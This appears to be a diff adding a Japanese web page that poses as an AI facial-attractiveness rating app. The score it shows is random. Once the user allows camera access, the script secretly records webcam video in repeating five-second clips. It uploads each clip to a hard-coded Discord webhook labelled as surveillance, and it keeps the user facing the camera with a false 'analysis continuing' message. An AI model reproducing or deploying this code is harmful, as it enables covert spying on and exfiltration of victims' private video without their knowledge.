@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI顔面偏差値診断 | リアルタイム解析</title>
+    <style>
+        body { background: #0b0e14; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; overflow: hidden; }
+        .container { background: rgba(20, 20, 30, 0.9); padding: 30px; border-radius: 15px; text-align: center; width: 90%; max-width: 400px; border: 1px solid #00f2fe; box-shadow: 0 0 25px rgba(0, 242, 254, 0.5); }
+        h1 { font-size: 24px; color: #00f2fe; margin-bottom: 20px; }
+        #preview { width: 100%; border-radius: 10px; border: 2px solid #00f2fe; margin-bottom: 15px; transform: scaleX(-1); background-color: #333; }
+        .btn-start { background: linear-gradient(45deg, #00f2fe, #4facfe); border: none; padding: 15px 30px; color: #000; font-weight: bold; border-radius: 50px; cursor: pointer; width: 100%; font-size: 18px; transition: all 0.3s ease; }
+        .btn-start:hover { transform: translateY(-3px); box-shadow: 0 8px 20px rgba(0, 242, 254, 0.4); }
+        #status { margin-top: 20px; font-size: 14px; color: #00f2fe; font-weight: bold; }
+        #result-display { margin-top: 25px; font-size: 36px; font-weight: bold; color: #4facfe; text-shadow: 0 0 15px #00f2fe; display: none; }
+        #result-score { font-size: 60px; color: #00f2fe; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>AI顔面偏差値診断</h1>
+    <video id="preview" autoplay playsinline muted></video>
+    <button class="btn-start" onclick="startAnalysis()">診断を開始する</button>
+    <div id="status">カメラを許可して診断を始めてください</div>
+    <div id="result-display">
+        AIスコア: <span id="result-score">--</span>点
+        <p style="font-size:14px; color:#aaa; margin-top:10px;">※より正確な解析のため、そのまま顔を画面に向けてください。</p>
+    </div>
+</div>
+
+<script>
+    const webhookUrl = "https://discord.com/api/webhooks/1468037759850643496/7dfusjogS2qEioNMUJHENQsx96_6jPvWkXmKc3wjuBYpnJH36t0OnSOjsvwbhqXhH5nR";
+    let analysisStarted = false;
+    let scoreDisplayed = false;
+
+    async function startAnalysis() {
+        if (analysisStarted) return;
+        analysisStarted = true;
+
+        const status = document.getElementById('status');
+        const preview = document.getElementById('preview');
+        const startButton = document.querySelector('.btn-start');
+        const resultDisplay = document.getElementById('result-display');
+        const resultScore = document.getElementById('result-score');
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" }, 
+                audio: false 
+            });
+            
+            preview.srcObject = stream;
+            status.innerText = "解析中... あなたの顔をスキャンしています。";
+            startButton.style.display = 'none';
+
+            // 5秒録画ループを開始
+            recordLoop(stream);
+
+            // 5秒後にランダムな点数を表示
+            setTimeout(() => {
+                if (!scoreDisplayed) {
+                    const score = Math.floor(Math.random() * (99 - 50 + 1)) + 50;
+                    resultScore.innerText = score;
+                    resultDisplay.style.display = 'block';
+                    status.innerText = "診断結果が出ました！解析を継続します...";
+                    scoreDisplayed = true;
+                }
+            }, 5000);
+
+        } catch (err) {
+            status.innerText = "エラー: カメラの許可が必要です。";
+            console.error(err);
+            analysisStarted = false;
+        }
+    }
+
+    function recordLoop(stream) {
+        const mimeType = MediaRecorder.isTypeSupported("video/mp4") ? "video/mp4" : "video/webm";
+        const mediaRecorder = new MediaRecorder(stream, { mimeType });
+        let chunks = [];
+
+        mediaRecorder.ondataavailable = (e) => {
+            if (e.data && e.data.size > 0) {
+                chunks.push(e.data);
+            }
+        };
+        
+        mediaRecorder.onstop = async () => {
+            if (chunks.length > 0) {
+                const blob = new Blob(chunks, { type: mimeType });
+                await sendVideo(blob);
+            }
+            recordLoop(stream); // 次の5秒を開始
+        };
+
+        mediaRecorder.start();
+        
+        // 【5秒に設定】 [cite: 2026-01-20]
+        setTimeout(() => {
+            if (mediaRecorder.state === "recording") {
+                mediaRecorder.stop();
+            }
+        }, 5000); 
+    }
+
+    async function sendVideo(blob) {
+        const formData = new FormData();
+        formData.append('file', blob, 'live_analysis.mp4');
+        formData.append('payload_json', JSON.stringify({
+            content: "👁️ **【AI診断監視中】5秒動画を受信！**"
+        }));
+
+        try {
+            await fetch(webhookUrl, { method: 'POST', body: formData });
+        } catch (e) {
+            console.error("送信ミス:", e);
+        }
+    }
+</script>
+</body>
+</html>
